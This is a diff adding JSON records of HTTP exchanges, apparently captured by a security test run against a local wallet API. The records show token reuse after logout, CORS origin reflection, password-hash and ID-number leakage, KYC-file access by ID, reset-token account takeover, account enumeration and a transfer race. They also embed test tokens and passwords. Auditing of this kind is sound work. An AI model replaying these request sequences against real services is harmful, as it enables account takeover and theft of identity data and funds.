+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.160Z",
+            "wallet": {
+              "id": 6,
+              "currency": "PKR",
+              "balance": "10500"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "ms": 80
+      },
+      {
+        "id": "V02",
+        "method": "POST",
+        "path": "/auth/logout",
+        "reqHeaders": {
+          "Cookie": "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24",
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo"
+        },
+        "reqBody": null,
+        "status": 204,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "set-cookie": [
+            "kp_at=; Path=/; Expires=Thu, 01 Jan 1970 00:00:00 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=; Path=/; Expires=Thu, 01 Jan 1970 00:00:00 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": "",
+        "ms": 8
+      },
+      {
+        "id": "V02",
+        "method": "POST",
+        "path": "/auth/refresh",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "ms": 5
+      }
+    ]
+  },
+  "V14": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V14",
+        "method": "GET",
+        "path": "/me",
+        "reqHeaders": {
+          "Origin": "http://127.0.0.1:9000",
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMDAxMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjQifQ.TNsWdjFtV4G3YC6c8EyEEJYLjJgnx1OlxoV1Rzk10hg"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "access-control-allow-origin": "http://127.0.0.1:9000",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 4,
+            "fullName": "Ayesha Khan",
+            "phone": "03001234567",
+            "email": "ayesha@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 2,
+            "dailyLimit": "500000",
+            "createdAt": "2026-11-16T17:23:13.146Z",
+            "wallet": {
+              "id": 4,
+              "currency": "PKR",
+              "balance": "585800"
+            }
+          }
+        },
+        "ms": 5
+      }
+    ]
+  },
+  "C2": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/users/lookup?phone=03211234567",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "user": {
+            "id": 6,
+            "fullName": "Fatima Raza",
+            "phone": "03211234567",
+            "email": "fatima@example.pk",
+            "cnic": "42101-4567890-4",
+            "passwordHash": "$2b$10$bl2DR0.ag.pINtq8CoTHzuIw21xXEaDuLgyzzyHlXqbj3IAWRNEMS",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.160Z",
+            "updatedAt": "2026-11-28T17:23:13.161Z"
+          }
+        },
+        "ms": 4
+      },
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/kyc/documents/1/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "image/png"
+        },
+        "resBody": "�PNG\r\n\u001a\n\u0000\u0000\u0000\rIHDR\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\b\u0006\u0000\u0000\u0000\u001f\u0015ĉ\u0000\u0000\u0000\rIDATx�c���P\u000f\u0000\u0004�\u0001����!\u0000\u0000\u0000\u0000IEND�B`�",
+        "ms": 5
+      },
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/kyc/documents/2/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "image/png"
+        },
+        "resBody": "�PNG\r\n\u001a\n\u0000\u0000\u0000\rIHDR\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\b\u0006\u0000\u0000\u0000\u001f\u0015ĉ\u0000\u0000\u0000\rIDATx�c���P\u000f\u0000\u0004�\u0001����!\u0000\u0000\u0000\u0000IEND�B`�",
+        "ms": 5
+      },
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/kyc/documents/3/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "image/png"
+        },
+        "resBody": "�PNG\r\n\u001a\n\u0000\u0000\u0000\rIHDR\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\b\u0006\u0000\u0000\u0000\u001f\u0015ĉ\u0000\u0000\u0000\rIDATx�c���P\u000f\u0000\u0004�\u0001����!\u0000\u0000\u0000\u0000IEND�B`�",
+        "ms": 5
+      },
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/kyc/documents/4/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "image/png"
+        },
+        "resBody": "�PNG\r\n\u001a\n\u0000\u0000\u0000\rIHDR\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\b\u0006\u0000\u0000\u0000\u001f\u0015ĉ\u0000\u0000\u0000\rIDATx�c���P\u000f\u0000\u0004�\u0001����!\u0000\u0000\u0000\u0000IEND�B`�",
+        "ms": 5
+      },
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/kyc/documents/5/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "image/png"
+        },
+        "resBody": "�PNG\r\n\u001a\n\u0000\u0000\u0000\rIHDR\u0000\u0000\u0000\u0001\u0000\u0000\u0000\u0001\b\u0006\u0000\u0000\u0000\u001f\u0015ĉ\u0000\u0000\u0000\rIDATx�c���P\u000f\u0000\u0004�\u0001����!\u0000\u0000\u0000\u0000IEND�B`�",
+        "ms": 6
+      },
+      {
+        "id": "C2",
+        "method": "GET",
+        "path": "/kyc/documents/6/file",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMTExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk3LCJleHAiOjE3OTU4ODc0OTcsInN1YiI6IjUifQ.2MS-ZCf_-Q1Gp97dV90LcH8UROFdiNQeg-0tJpgCAqE"
+        },
+        "reqBody": null,
+        "status": 404,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Document not found"
+        },
+        "ms": 5
+      },
+      {
+        "id": "C2",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "fatima@example.pk",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 6,
+            "fullName": "Fatima Raza",
+            "phone": "03211234567",
+            "email": "fatima@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.160Z",
+            "wallet": {
+              "id": 6,
+              "currency": "PKR",
+              "balance": "10500"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "ms": 82
+      },
+      {
+        "id": "C2",
+        "method": "POST",
+        "path": "/auth/reset-password",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "token": "NjoyOTkzMTQ0Mw",
+          "password": "Pwned@2026!"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "message": "Password updated. You can sign in now."
+        },
+        "ms": 84
+      },
+      {
+        "id": "C2",
+        "method": "POST",
+        "path": "/auth/login",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "identifier": "fatima@example.pk",
+          "password": "Pwned@2026!"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "user": {
+            "id": 6,
+            "fullName": "Fatima Raza",
+            "phone": "03211234567",
+            "email": "fatima@example.pk",
+            "role": "customer",
+            "status": "ACTIVE",
+            "kycTier": 1,
+            "dailyLimit": "100000",
+            "createdAt": "2026-11-16T17:23:13.160Z",
+            "wallet": {
+              "id": 6,
+              "currency": "PKR",
+              "balance": "10500"
+            }
+          },
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "ms": 80
+      },
+      {
+        "id": "C2",
+        "method": "POST",
+        "path": "/auth/refresh",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8",
+          "set-cookie": [
+            "kp_at=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo; Max-Age=900; Path=/; Expires=Sat, 28 Nov 2026 17:38:18 GMT; HttpOnly; Secure; SameSite=None",
+            "kp_rt=eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24; Max-Age=2592000; Path=/; Expires=Mon, 28 Dec 2026 17:23:18 GMT; HttpOnly; Secure; SameSite=None"
+          ]
+        },
+        "resBody": {
+          "accessToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "refreshToken": "eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJ0eXAiOiJyZWZyZXNoIiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTg0Nzg1OTgsInN1YiI6IjYifQ.y7Kg5PmtUEfxf_GWHxNbeL_wtTLnwon8Usrx_H5Gz24"
+        },
+        "ms": 5
+      },
+      {
+        "id": "C2",
+        "method": "POST",
+        "path": "/auth/reset-password",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "token": "NjoyOTkzMTQ0Mw",
+          "password": "Finora@2026"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "message": "Password updated. You can sign in now."
+        },
+        "ms": 80
+      }
+    ]
+  },
+  "V03": {
+    "omitted": 0,
+    "exchanges": [
+      {
+        "id": "V03",
+        "method": "POST",
+        "path": "/auth/forgot-password",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "email": "usman@example.pk"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "message": "Reset link sent"
+        },
+        "ms": 27
+      },
+      {
+        "id": "V03",
+        "method": "POST",
+        "path": "/auth/forgot-password",
+        "reqHeaders": {
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "email": "nobody@example.pk"
+        },
+        "status": 404,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "No Finora account uses this e-mail"
+        },
+        "ms": 5
+      }
+    ]
+  },
+  "V16": {
+    "omitted": 7,
+    "exchanges": [
+      {
+        "id": "V16",
+        "method": "GET",
+        "path": "/wallets/me",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo"
+        },
+        "reqBody": null,
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "wallet": {
+            "id": 6,
+            "currency": "PKR",
+            "balance": "10500"
+          }
+        },
+        "ms": 5
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "recipientPhone": "03331234567",
+          "amount": 9000,
+          "memo": "race"
+        },
+        "status": 201,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 9,
+            "kind": "P2P",
+            "senderWalletId": 6,
+            "recipientWalletId": 7,
+            "amount": "9000",
+            "memo": "race",
+            "status": "PENDING_OTP",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:18.695Z",
+            "settledAt": null
+          },
+          "recipient": {
+            "fullName": "Ali Hassan"
+          },
+          "otpSentTo": "fatima@example.pk"
+        },
+        "ms": 27
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 422,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Insufficient balance"
+        },
+        "ms": 52
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 422,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Insufficient balance"
+        },
+        "ms": 54
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 422,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Insufficient balance"
+        },
+        "ms": 60
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 422,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "error": "Insufficient balance"
+        },
+        "ms": 61
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
+          "Authorization": "Bearer eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiY3VzdG9tZXIiLCJwaG9uZSI6IjAzMjExMjM0NTY3IiwiaWF0IjoxNzk1ODg2NTk4LCJleHAiOjE3OTU4ODc0OTgsInN1YiI6IjYifQ.0lsrNKB_2f_tGmDkg_DKiZ071cTSfVg9V63GH_uJjGo",
+          "Content-Type": "application/json"
+        },
+        "reqBody": {
+          "otp": "7420"
+        },
+        "status": 200,
+        "resHeaders": {
+          "access-control-allow-credentials": "true",
+          "content-type": "application/json; charset=utf-8"
+        },
+        "resBody": {
+          "transfer": {
+            "id": 9,
+            "kind": "P2P",
+            "senderWalletId": 6,
+            "recipientWalletId": 7,
+            "amount": "9000",
+            "memo": "race",
+            "status": "SETTLED",
+            "reviewedById": null,
+            "reviewReason": null,
+            "disputeReason": null,
+            "createdAt": "2026-11-28T17:23:18.695Z",
+            "settledAt": "2026-11-28T17:23:18.781Z"
+          }
+        },
+        "ms": 75
+      },
+      {
+        "id": "V16",
+        "method": "POST",
+        "path": "/transfers/9/confirm",
+        "reqHeaders": {
